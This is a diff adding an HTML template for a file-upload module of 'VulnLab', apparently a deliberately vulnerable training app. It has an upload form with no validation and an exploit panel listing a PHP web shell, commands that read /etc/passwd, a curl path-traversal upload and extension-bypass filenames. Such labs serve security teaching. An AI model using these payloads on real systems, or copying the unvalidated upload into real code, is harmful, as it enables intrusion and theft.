@@ -1,0 +1,53 @@
+{% extends "vulnerable/base.html" %}
+{% block title %}File Upload — VulnLab{% endblock %}
+{% block content %}
+<div style="margin:2rem 0 1.5rem">
+  <div style="color:var(--dim);font-size:.75rem;letter-spacing:.15em;margin-bottom:.5rem">// VULNERABILITY MODULE 07</div>
+  <h1>FILE UPLOAD</h1>
+  <span class="vuln-badge">UNRESTRICTED UPLOAD</span><span class="vuln-badge" style="margin-left:.5rem">PATH TRAVERSAL</span>
+</div>
+<div class="grid-2" style="margin-bottom:1.5rem">
+  <div class="card">
+    <div class="card-header"><div class="dot dot-red"></div><span class="card-title">POST /upload — no validation</span></div>
+    <div class="card-body">
+      {% if uploaded %}<div class="alert alert-red">Uploaded: {{ uploaded }} → <a href="/uploads/{{ uploaded }}">/uploads/{{ uploaded }}</a></div>{% endif %}
+      {% if error %}<div class="alert alert-red">{{ error }}</div>{% endif %}
+      <form method="POST" action="/upload" enctype="multipart/form-data">
+        <div class="form-group"><label>SELECT FILE (any type accepted!)</label><input type="file" name="file" style="color:var(--text)"></div>
+        <button type="submit" class="btn btn-red">UPLOAD</button>
+      </form>
+      <hr>
+      <h3>Uploaded Files</h3>
+      {% if files %}{% for f in files %}
+      <div style="padding:.4rem 0;border-bottom:1px solid var(--border)">
+        <a href="/uploads/{{ f }}" style="color:var(--amber)">{{ f }}</a>
+      </div>
+      {% endfor %}{% else %}<p>No files uploaded yet.</p>{% endif %}
+    </div>
+  </div>
+  <div class="card">
+    <div class="card-header"><span class="card-title">Exploit Payloads</span></div>
+    <div class="card-body">
+      <h3>Webshell Upload</h3>
+      <div class="code-block red" style="font-size:.75rem"># Create shell.php:
+&lt;?php system($_GET['cmd']); ?&gt;
+
+# Upload it, then:
+GET /uploads/shell.php?cmd=whoami
+GET /uploads/shell.php?cmd=cat+/etc/passwd
+GET /uploads/shell.php?cmd=ls+-la</div>
+      <h3>Path Traversal in Filename</h3>
+      <div class="code-block red" style="font-size:.75rem"># Filename: ../templates/evil.html
+# Overwrites application template!
+
+# Using curl:
+curl -F "file=@shell.py;filename=../evil.py" \
+  http://localhost:5000/upload</div>
+      <h3>Double Extension Bypass</h3>
+      <div class="code-block red" style="font-size:.75rem">shell.php.jpg  → bypasses extension check
+shell.php%00.jpg → null byte truncation
+shell.PhP  → case-insensitive bypass</div>
+    </div>
+  </div>
+</div>
+{% endblock %}
